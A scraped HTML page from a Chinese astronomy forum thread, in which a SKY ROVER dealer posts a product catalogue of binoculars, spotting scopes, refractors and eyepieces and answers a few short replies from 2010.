+&nbsp;&nbsp;（便捷的中调设计方便调焦，棱镜专业PC相位膜提高亮度，目镜平场设计观测更加舒适，复合中调手轮调焦更精确，全表面超宽带FMC镀膜聚光能力更强，低色散ED材料还原真实色彩）<br />
+<br />
+<br />
+<br />
+狙击手系列<br />
+&nbsp;&nbsp;保罗型<br />
+&nbsp; &nbsp; 7x50<br />
+&nbsp; &nbsp; 8x40<br />
+&nbsp; &nbsp; 10x50<br />
+&nbsp;&nbsp;（分调设计保证高密封性，全铝合金结构坚固耐用，全表面超宽带FMC镀膜聚光能力更强）<br />
+<br />
+&nbsp;&nbsp;屋脊型<br />
+&nbsp; &nbsp; 8x42<br />
+&nbsp; &nbsp; 10x42<br />
+&nbsp; &nbsp; 8x42ED<br />
+&nbsp; &nbsp; 10x42ED<br />
+&nbsp;&nbsp;（便捷的中调设计方便调焦，时尚中空设计美观大方更人性化，镁合金镜身轻巧耐用，全表面超宽带FMC镀膜聚光能力更强，棱镜专业PC相位膜提高亮度，低色散ED材料还原真实色彩）<br />
+<br />
+&nbsp;&nbsp;观靶镜<br />
+&nbsp; &nbsp; 16-48x65<br />
+&nbsp; &nbsp; 20-60x80<br />
+&nbsp; &nbsp; 16-48x65ED<br />
+&nbsp; &nbsp; 20-60x80ED<br />
+&nbsp;&nbsp;（方便的双速调焦设计，标准照相接口和脚架螺纹，全表面超宽带FMC镀膜聚光能力更强，低色散ED玻璃还原真实色彩）<br />
+<br />
+<br />
+<br />
+徒步系列<br />
+&nbsp;&nbsp;保罗型<br />
+&nbsp; &nbsp; 7x50<br />
+&nbsp; &nbsp; 8x45<br />
+&nbsp; &nbsp; 10x50<br />
+&nbsp;&nbsp;（便捷的中调设计，时尚外观，全表面超宽带FMC镀膜提高聚光能力）<br />
+<br />
+&nbsp;&nbsp;屋脊型<br />
+&nbsp; &nbsp; 8x42<br />
+&nbsp; &nbsp; 10x42<br />
+&nbsp;&nbsp;（便捷的中调设计方便调焦，棱镜专业PC相位膜提高亮度，全表面FMC镀膜提高聚光能力）<br />
+<br />
+<br />
+<br />
+红山系列<br />
+&nbsp;&nbsp;屋脊型<br />
+&nbsp; &nbsp; 8x42（中调，宽带镀膜)<br />
+&nbsp; &nbsp; 10x42（中调，宽带镀膜)<br />
+<br />
+&nbsp;&nbsp;观靶镜<br />
+&nbsp; &nbsp; 15-45x60（标准照相接口，宽带镀膜)<br />
+&nbsp; &nbsp; 20-60x80（标准照相接口，宽带镀膜)<br />
+<br />
+<br />
+<br />
+天文望远镜系列<br />
+&nbsp; &nbsp; 70ED f-6（高贵白色珠光漆，双速无齿调焦座，轻便软包包装，带标准螺纹的L型支架可实现快速方便的观测)<br />
+<br />
+&nbsp; &nbsp; 70ED f-6（时尚碳纤材料，双速无齿调焦座，轻便软包包装，带标准螺纹的L型支架可实现快速方便的观测)<br />
+<br />
+&nbsp; &nbsp; 80ED f-7（高贵白色珠光漆，双速无齿调焦座，精美铝箱包装)<br />
+<br />
+&nbsp; &nbsp; 80ED f-7（时尚碳纤材料，双速无齿调焦座，精美铝箱包装，带标准螺纹的L型支架可实现快速方便的观测)<br />
+<br />
+&nbsp; &nbsp; 102ED f-7（高贵白色珠光漆，双速无齿调焦座，精美铝箱包装)<br />
+<br />
+&nbsp; &nbsp; 110ED f-7（高贵白色珠光漆，双速无齿调焦座，精美铝箱包装)<br />
+<br />
+<br />
+<br />
+天文望远镜配件<br />
+&nbsp; &nbsp; WA目镜（广角60°-65°)<br />
+<br />
+&nbsp; &nbsp; SWA目镜（广角70°，长出瞳，旋转眼罩设计)<br />
+<br />
+&nbsp; &nbsp; UWA目镜（超广角82°，长出瞳，旋转眼罩设计)<br />
+<br />
+&nbsp; &nbsp; EF目镜（平场设计，53°-65°，长出瞳，旋转眼罩设计)<br />
+<br />
+&nbsp; &nbsp; ZOOM变倍目镜（广角42°-66°长出瞳，旋转眼罩设计)<br />
+<br />
+&nbsp; &nbsp; 2英寸ED目镜（广角68°，低色散ED玻璃还原真实色彩，旋转眼罩设计)<br />
+<br />
+&nbsp;&nbsp;红点寻星镜（全金属设计，4种LED发光模式，7种不同的亮度调节）<br />
+<br />
+&nbsp; &nbsp; 2英寸平面反射镜（99%高反介质膜，内部消除杂光处理，含2寸转1.25寸转接环）<br />
+<br />
+&nbsp; &nbsp; 2英寸正像镜（棱镜设计，内部消除杂光处理，含2寸转1.25寸转接环）<br />
+<br />
+&nbsp; &nbsp; 1.25英寸双目头（双目转换装置，全金属结构，FMC，BAK-4棱镜，1.25寸接口）<br />
+<br />
+&nbsp; &nbsp; 1.6X增倍镜<br />
+<br />
+&nbsp; &nbsp; 2X增倍镜</td></tr></table>
+<div class="ptg mbm mtn">
+<a title="ROVER" href="misc.php?mod=tag&amp;id=03877" target="_blank">ROVER</a>, <a title="Sky" href="misc.php?mod=tag&amp;id=4117" target="_blank">Sky</a>, <a title="目录" href="misc.php?mod=tag&amp;id=30538" target="_blank">目录</a></div>
+
+</div>
+<div id="comment_1543092" class="cm">
+</div>
+
+<div id="post_rate_div_1543092"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div id="p_btn" class="mtw mbm hm cl">
+<div class="tshare cl">
+<b>分享到:&nbsp;</b>
+
+<a href="https://bbs.imufu.cn/home.php?mod=spacecp&ac=plugin&id=qqconnect:spacecp&pluginop=share&sh_type=4&thread_id=134782" id="k_share_to_qq" title="QQ好友和群" target="_blank"><i><img src="static/image/common/qq_share.png" alt="QQ好友和群" />QQ好友和群</i></a>
+<a href="#" id="k_qqshare" onclick="postToQzone();return false;" title="QQ空间"><i><img src="static/image/common/qzone.gif" alt="QQ空间" />QQ空间</i></a>
+</div>
+<a href="https://bbs.imufu.cn/home.php?mod=spacecp&amp;ac=favorite&amp;type=thread&amp;id=134782&amp;formhash=94b4c5d3" id="k_favorite" onclick="showWindow(this.id, this.href, 'get', 0);" onmouseover="this.title = $('favoritenumber').innerHTML + ' 人收藏'" title="收藏本帖"><i><em class="fico-star fc-l" title="收藏"></em>收藏<span id="favoritenumber" style="display:none">0</span></i></a>
+<a class="followp" href="home.php?mod=spacecp&amp;ac=follow&amp;op=relay&amp;tid=134782&amp;from=forum" onclick="showWindow('relaythread', this.href, 'get', 0);" title="转播求扩散"><i><em class="fico-launch fc-p" title="转播"></em>转播</i></a>
+<a class="sharep" href="home.php?mod=spacecp&amp;ac=share&amp;type=thread&amp;id=134782" onclick="showWindow('sharethread', this.href, 'get', 0);" title="分享推精华"><i><em class="fico-share fc-p" title="分享"></em>分享</i></a>
+<a href="https://bbs.imufu.cn/forum.php?mod=collection&amp;action=edit&amp;op=addthread&amp;tid=134782" id="k_collect" onclick="showWindow(this.id, this.href);return false;" onmouseover="this.title = $('collectionnumber').innerHTML + ' 人淘帖'" title="淘好帖进专辑"><i><em class="fico-collection fc-p" alt="淘帖"></em>淘帖<span id="collectionnumber" style="display:none">0</span></i></a>
+<a id="recommend_add" href="forum.php?mod=misc&amp;action=recommend&amp;do=add&amp;tid=134782&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = $('recommendv_add').innerHTML + ' 人顶~'" title="顶一下"><i><em class="fico-thumbup fc-l" title="顶~"></em>顶~<span id="recommendv_add" style="display:none">0</span></i></a>
+<a id="recommend_subtract" href="forum.php?mod=misc&amp;action=recommend&amp;do=subtract&amp;tid=134782&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = $('recommendv_subtract').innerHTML + ' 人砸~'" title="踩一下"><i><em class="fico-thumbdown fc-n" title="砸~"></em>砸~<span id="recommendv_subtract" style="display:none">0</span></i></a>
+</div>
+<div class="mtw mbw">
+<h3 class="pbm mbm bbda">相关帖子</h3>
+<ul class="xl xl2 cl"><li>&#8226; <a href="https://bbs.imufu.cn/thread-233432-1-1.html" title="体验完毕出 sky rover 旗云10.5x70  1600元" target="_blank">体验完毕出 sky rover 旗云10.5x70  1600元</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-232929-1-1.html" title="可能是国内最全的好奇号火星车，及整装发射资料" target="_blank">可能是国内最全的好奇号火星车，及整装发射资料</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-232926-1-1.html" title="好奇号火星车、美国科学家和民众欢呼雀跃背后是科学素质" target="_blank">好奇号火星车、美国科学家和民众欢呼雀跃背后是科学素质</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-222413-1-1.html" title="天文学杂志网站酷图类总目录" target="_blank">天文学杂志网站酷图类总目录</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-204683-1-1.html" title="备份帖◆半年来收集的Youtube天文教程、器材视频，原帖失效." target="_blank">备份帖◆半年来收集的Youtube天文教程、器材视频，原帖失效.</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-155285-1-1.html" title="这里有没有朋友用过信达的 Sky Watcher 120/600 EQ3-D折射式" target="_blank">这里有没有朋友用过信达的 Sky Watcher 120/600 EQ3-D折射式</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-155228-1-1.html" title="SKY WATCHER没有单卖主镜么？？" target="_blank">SKY WATCHER没有单卖主镜么？？</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-155095-1-1.html" title="准备入手Sky Watcher 102/1000 EQ3-D" target="_blank">准备入手Sky Watcher 102/1000 EQ3-D</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-154722-1-1.html" title="关于美国原版7.0等便携彩色星图册（Pocket Sky Atlas）" target="_blank">关于美国原版7.0等便携彩色星图册（Pocket Sky Atlas）</a></li>
+<li>&#8226; <a href="https://bbs.imufu.cn/thread-260464-1-1.html" title="人类火星九年探索里程精选，并祝贺G版荣升超级版主" target="_blank">人类火星九年探索里程精选，并祝贺G版荣升超级版主</a></li>
+</ul>
+</div>
+<div class="sign" style="max-height:100px;"><a href="http://www.sky-rover.cn" target="_blank">SKY ROVER精品望远镜系列</a><br />
+公司地址：云南省昆明市高新区科华路21号左岸公寓B栋3单元403室<br />
+联系电话：0871-64605908&nbsp; &nbsp;&nbsp; &nbsp; 联系人：黄先生（QQ:1617209768）<br />
+淘宝店铺专卖：<a href="https://shop588996410.taobao.com/" target="_blank">https://shop588996410.taobao.com/</a><br />
+网址：<a href="http://www.sky-rover.com" target="_blank">www.sky-rover.com</a></div>
+</td>
+</tr>
+<tr id="_postposition1543092"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;reppost=1543092&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1543092" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1543092', 'misc.php?mod=report&rtype=post&rid=1543092&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1543092_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=stick&amp;idtype=tid&amp;id=134782" id="a_stick" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/stick.small.gif" />置顶卡</a></li>
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=highlight&amp;idtype=tid&amp;id=134782" id="a_stick" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/highlight.small.gif" />变色卡</a></li>
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=jack&amp;idtype=tid&amp;id=134782" id="a_jack" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/jack.small.gif" />千斤顶</a></li>
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1543092:134782" id="a_namepost_1543092" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1543092')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+<div class="a_p"><a href="http://scope.taobao.com" target="_blank" style="font-size: 9p">购买望远镜就在牧夫天文商城</a></div></td>
+</tr>
+</table>
+</div><div id="post_1543142" ><table id="pid1543142" class="plhin" summary="pid1543142" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1543142"   id="postnum1543142" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+沙发</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-14745.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=14745&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon1543142" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-14745.html" target="_blank" class="xi2">水星人</a>
+<em id="authorposton1543142">发表于 2010-5-16 13:47</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=14745" rel="nofollow">只看该作者</a>
+来自： 中国–辽宁–本溪 联通</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1543142">
+建议LZ换个字体颜色，这个颜色看不清！</td></tr></table>
+
+</div>
+<div id="comment_1543142" class="cm">
+</div>
+
+<h3 class="psth xs1"><span class="icon_ring vm"></span>评分</h3>
+<dl id="ratelog_1543142" class="rate">
+<dd style="margin:0">
+<div id="post_rate_1543142"></div>
+<table class="ratl">
+<tr>
+<th class="xw1" width="120"><a href="https://bbs.imufu.cn/forum.php?mod=misc&amp;action=viewratings&amp;tid=134782&amp;pid=1543142" onclick="showWindow('viewratings', this.href)" title="查看全部评分"> 参与人数 <span class="xi1">1</span></a></th><th class="xw1" width="80">牧夫币 <i><span class="xi1">+10</span></i></th>
+<th>
+<a href="javascript:;" onclick="toggleRatelogCollapse('ratelog_1543142', this);" class="y xi2 op">收起</a>
+<i class="txt_h">理由</i>
+</th>
+</tr>
+<tbody class="ratl_l"><tr id="rate_1543142_81139">
+<td>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a> <a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank">天虎</a>
+</td><td class="xi1"> + 10</td>
+<td class="xg1">谢谢意见</td>
+</tr>
+</tbody>
+</table>
+<p class="ratc">
+<a href="https://bbs.imufu.cn/forum.php?mod=misc&amp;action=viewratings&amp;tid=134782&amp;pid=1543142" onclick="showWindow('viewratings', this.href)" title="查看全部评分" class="xi2">查看全部评分</a>
+</p>
+</dd>
+</dl>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><strong><font color="Blue">你静静地居住在我的心里，如同满月居于夜空！</font></strong></div>
+</td>
+</tr>
+<tr id="_postposition1543142"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1543142&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1543142&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1543142').innerHTML ? $('review_support_1543142').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1543142"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1543142&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1543142').innerHTML ? $('review_against_1543142').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1543142"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1543142" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1543142', 'misc.php?mod=report&rtype=post&rid=1543142&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1543142_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1543142:134782" id="a_namepost_1543142" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1543142')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_1543149" ><table id="pid1543149" class="plhin" summary="pid1543149" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1543149"   id="postnum1543149" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+板凳</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-76375.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=76375&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon1543149" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-76375.html" target="_blank" class="xi2">大众天文</a>
+<em id="authorposton1543149">发表于 2010-5-16 13:54</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=76375" rel="nofollow">只看该作者</a>
+来自： 中国–北京–北京 驰骏网络BCIS海淀黄庄机房</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1543149">
+要能添上图片就更好了<img src="static/image/smiley/default/070821_01.jpg" smilieid="170" border="0" alt="" /></td></tr></table>
+
+</div>
+<div id="comment_1543149" class="cm">
+</div>
+
+<h3 class="psth xs1"><span class="icon_ring vm"></span>评分</h3>
+<dl id="ratelog_1543149" class="rate">
+<dd style="margin:0">
+<div id="post_rate_1543149"></div>
+<table class="ratl">
+<tr>
+<th class="xw1" width="120"><a href="https://bbs.imufu.cn/forum.php?mod=misc&amp;action=viewratings&amp;tid=134782&amp;pid=1543149" onclick="showWindow('viewratings', this.href)" title="查看全部评分"> 参与人数 <span class="xi1">1</span></a></th><th class="xw1" width="80">牧夫币 <i><span class="xi1">+10</span></i></th>
+<th>
+<a href="javascript:;" onclick="toggleRatelogCollapse('ratelog_1543149', this);" class="y xi2 op">收起</a>
+<i class="txt_h">理由</i>
+</th>
+</tr>
+<tbody class="ratl_l"><tr id="rate_1543149_81139">
+<td>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a> <a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank">天虎</a>
+</td><td class="xi1"> + 10</td>
+<td class="xg1">谢谢意见</td>
+</tr>
+</tbody>
+</table>
+<p class="ratc">
+<a href="https://bbs.imufu.cn/forum.php?mod=misc&amp;action=viewratings&amp;tid=134782&amp;pid=1543149" onclick="showWindow('viewratings', this.href)" title="查看全部评分" class="xi2">查看全部评分</a>
+</p>
+</dd>
+</dl>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;">看帖回帖是一种美德<br />
+QQ：1405370126</div>
+</td>
+</tr>
+<tr id="_postposition1543149"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1543149&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1543149&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1543149').innerHTML ? $('review_support_1543149').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1543149"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1543149&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1543149').innerHTML ? $('review_against_1543149').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1543149"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1543149" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1543149', 'misc.php?mod=report&rtype=post&rid=1543149&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1543149_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1543149:134782" id="a_namepost_1543149" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1543149')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_1543159" ><table id="pid1543159" class="plhin" summary="pid1543159" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1543159"   id="postnum1543159" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+地板</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<em class="authicn fico-person fic4 fnmr vm" id="authicon1543159" title="楼主"></em>
+&nbsp;楼主<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2">天虎</a>
+<em id="authorposton1543159">发表于 2010-5-16 14:06</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=81139" rel="nofollow">只看该作者</a>
+来自： 中国–云南–昆明 电信</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1543159">
+<strong>回复 <a href="http://www.astronomy.com.cn/bbs/redirect.php?goto=findpost&amp;pid=1543142&amp;ptid=134782" target="_blank">2#</a> <i>水星人</i> </strong><br />
+<br />
+<br />
+&nbsp; &nbsp; 谢谢提醒，已经改过来了</td></tr></table>
+
+</div>
+<div id="comment_1543159" class="cm">
+</div>
+
+<div id="post_rate_div_1543159"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><a href="http://www.sky-rover.cn" target="_blank">SKY ROVER精品望远镜系列</a><br />
+公司地址：云南省昆明市高新区科华路21号左岸公寓B栋3单元403室<br />
+联系电话：0871-64605908&nbsp; &nbsp;&nbsp; &nbsp; 联系人：黄先生（QQ:1617209768）<br />
+淘宝店铺专卖：<a href="https://shop588996410.taobao.com/" target="_blank">https://shop588996410.taobao.com/</a><br />
+网址：<a href="http://www.sky-rover.com" target="_blank">www.sky-rover.com</a></div>
+</td>
+</tr>
+<tr id="_postposition1543159"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1543159&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1543159&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1543159').innerHTML ? $('review_support_1543159').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1543159"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1543159&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1543159').innerHTML ? $('review_against_1543159').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1543159"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1543159" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1543159', 'misc.php?mod=report&rtype=post&rid=1543159&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1543159_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=1543159:134782" id="a_namepost_1543159" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_1543159')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_1543161" ><table id="pid1543161" class="plhin" summary="pid1543161" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=134782&pid=1543161"   id="postnum1543161" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+地窖</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<em class="authicn fico-person fic4 fnmr vm" id="authicon1543161" title="楼主"></em>
+&nbsp;楼主<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2">天虎</a>
+<em id="authorposton1543161">发表于 2010-5-16 14:08</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=134782&amp;page=1&amp;authorid=81139" rel="nofollow">只看该作者</a>
+来自： 中国–云南–昆明 电信</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_1543161">
+回复 3# 大众天文<br />
+<br />
+呵呵，图片明天传上来<img src="static/image/smiley/default/070821_19.jpg" smilieid="179" border="0" alt="" /></td></tr></table>
+
+</div>
+<div id="comment_1543161" class="cm">
+</div>
+
+<div id="post_rate_div_1543161"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><a href="http://www.sky-rover.cn" target="_blank">SKY ROVER精品望远镜系列</a><br />
+公司地址：云南省昆明市高新区科华路21号左岸公寓B栋3单元403室<br />
+联系电话：0871-64605908&nbsp; &nbsp;&nbsp; &nbsp; 联系人：黄先生（QQ:1617209768）<br />
+淘宝店铺专卖：<a href="https://shop588996410.taobao.com/" target="_blank">https://shop588996410.taobao.com/</a><br />
+网址：<a href="http://www.sky-rover.com" target="_blank">www.sky-rover.com</a></div>
+</td>
+</tr>
+<tr id="_postposition1543161"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=152&amp;tid=134782&amp;repquote=1543161&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=134782&amp;pid=1543161&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_1543161').innerHTML ? $('review_support_1543161').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_1543161"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=134782&amp;pid=1543161&amp;hash=94b4c5d3"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_1543161').innerHTML ? $('review_against_1543161').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_1543161"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_1543161" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport1543161', 'misc.php?mod=report&rtype=post&rid=1543161&tid=134782&fid=152', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_1543161_menu" class="p_pop mgcmn" style="display: none;">
